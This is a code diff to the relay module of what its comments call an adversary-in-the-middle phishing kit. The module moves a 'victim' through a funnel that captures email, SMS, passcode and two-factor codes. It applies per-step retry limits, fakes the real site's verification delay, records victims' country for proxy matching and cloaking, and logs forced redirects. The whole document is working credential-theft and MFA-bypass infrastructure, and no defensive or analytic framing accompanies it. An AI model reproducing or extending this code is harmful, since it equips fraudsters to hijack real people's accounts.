@@ -3,7 +3,10 @@
 /*
  * The relay event bus — the heart of the AiTM structure.
  * Wrong-code limits are PER STEP: 3 wrong entries of any single code
- * (email, sms, passcode, twofa, sms2, twofa2) resets the funnel.
+ * resets the funnel.
+ *
+ * Geo: stores BOTH the full country name (for admin display) and the
+ * ISO country code (for proxy matching / cloak).
  */
 
 const EventEmitter = require('events');
@@ -69,8 +72,8 @@ class Relay extends EventEmitter {
         geo.lookup(v.ip).then(function (g) {
           if (g && g.country) {
             v.geo = {
-              country: g.country,
-              countryCode: g.countryCode || '',
+              country: g.country,          /* full name: "Egypt" */
+              countryCode: g.countryCode || '', /* ISO code: "EG" */
               city: g.city,
               region: g.region
             };
@@ -124,7 +127,6 @@ class Relay extends EventEmitter {
     if (this.autoApprove) {
       const ok = this.validate(kind, code);
       const self = this;
-      // ~800ms: simulates the real-site round trip before verdict.
       setTimeout(function () {
         if (ok) self.approve(v, kind);
         else self.deny(v, kind);
@@ -132,9 +134,6 @@ class Relay extends EventEmitter {
     }
   }
 
-  /* Sim validator: if SIM_VALID_CODES is set, codes must match it.
-     Unset -> accept everything (demo mode). Live mode: the cashier
-     calls relay.deny() when the real site rejects a code. */
   validate(kind, code) {
     const list = (process.env.SIM_VALID_CODES || '')
       .split(/[;,]/).map(function (s) { return s.trim(); }).filter(Boolean);
@@ -149,9 +148,6 @@ class Relay extends EventEmitter {
     this.emit('update', v);
   }
 
-  /* A wrong code: counts PER STEP. The victim can retype until the
-     per-step limit is hit, then the funnel restarts from the email
-     page with a clean slate. */
   deny(v, kind) {
     v.submissions[kind + 'Status'] = 'denied';
     v.wrongCounts = v.wrongCounts || {};
@@ -182,6 +178,8 @@ class Relay extends EventEmitter {
 
   redirect(v, page) {
     if (!page) return;
+    console.log('[relay] redirect ' + v.id + ' -> ' + page +
+      ' (listeners: ' + (this.redirectListeners.get(v.id) || new Set()).size + ')');
     v.lockedStep += 1;
     v.lockedPage = page;
     this.notifyRedirect(v.id, page);
